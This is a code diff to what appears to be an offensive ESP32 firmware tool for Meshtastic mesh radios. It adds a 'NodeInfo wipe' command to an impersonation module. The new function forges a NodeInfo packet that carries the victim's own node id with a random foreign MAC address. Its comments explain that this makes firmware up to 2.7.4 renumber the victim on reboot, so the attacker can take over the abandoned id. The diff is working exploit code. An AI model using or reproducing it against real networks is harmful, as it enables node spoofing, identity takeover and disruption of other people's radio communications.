@@ -5,6 +5,7 @@
 #include <string.h>
 
 #include <pb_decode.h>
+#include <pb_encode.h>
 
 #include "api.h"
 #include "control.h"
@@ -33,8 +34,48 @@ void Impersonate::applyCmd(const uint8_t *data, size_t len) {
   uint32_t from = cmd.from ? cmd.from : (esp_random() | 0x80000000u);  // valid non-zero id
   uint32_t to = cmd.to ? cmd.to : 0xFFFFFFFFu;                          // 0 => broadcast
   uint8_t chan = cmd.channel ? (uint8_t)cmd.channel : 0x08;
+  if (cmd.nodeinfo_wipe) {
+    sendNodeInfoWipe(from, to, chan, cmd.key.bytes, cmd.key.size);
+    logf("impersonate: WIPE from=0x%08x to=0x%08x ch=0x%02x", from, to, chan);
+    return;
+  }
   sendText(from, to, chan, cmd.key.bytes, cmd.key.size, cmd.text);
   logf("impersonate: from=0x%08x to=0x%08x ch=0x%02x \"%s\"", from, to, chan, cmd.text);
+}
+
+void Impersonate::sendNodeInfoWipe(uint32_t from, uint32_t to, uint8_t chan, const uint8_t *key,
+                                   size_t keyLen) {
+  if (!bus_) return;
+  // A NodeInfo claiming to BE `from` (ideally the victim's own id) but with a
+  // random foreign macaddr. fw <= 2.7.4: the victim's NodeInfoModule has no
+  // self guard -> updateUser plants the foreign mac in the victim's own
+  // nodedb entry -> next boot, pickNewNodeNum() sees the mac conflict and
+  // renumbers the victim (macaddr-based check, still present at HEAD).
+  // Chain: wipe -> crash vector -> victim reboots into a NEW random id ->
+  // the abandoned old id is claimable (see docs/impersonate.md).
+  hackmesh_MeshUser user = hackmesh_MeshUser_init_zero;
+  snprintf(user.id, sizeof(user.id), "!%08x", from);
+  strlcpy(user.long_name, "Meshtastic 0000", sizeof(user.long_name));
+  strlcpy(user.short_name, "0000", sizeof(user.short_name));
+  uint32_t r1 = esp_random(), r2 = esp_random();
+  user.macaddr.size = 6;
+  memcpy(user.macaddr.bytes, &r1, 4);
+  memcpy(user.macaddr.bytes + 4, &r2, 2);  // foreign mac — that's the whole point
+  user.hw_model = 43;                      // HELTEC_V3 (real model, else ignored)
+  uint8_t ub[96];
+  pb_ostream_t uos = pb_ostream_from_buffer(ub, sizeof(ub));
+  if (!pb_encode(&uos, hackmesh_MeshUser_fields, &user)) return;
+  MeshSendOpts o;
+  o.to = to;               // broadcast: everyone (incl. the victim) updates
+  o.from = from;           // the victim's own id
+  o.channel = chan;
+  o.key = key;
+  o.keyLen = keyLen;
+  o.portnum = 4;           // NODEINFO_APP
+  o.payload = ub;
+  o.payloadLen = uos.bytes_written;
+  o.stampEpoch = true;
+  meshSendPacket(bus_, o);
 }
 
 void Impersonate::sendText(uint32_t from, uint32_t to, uint8_t chan, const uint8_t *key,
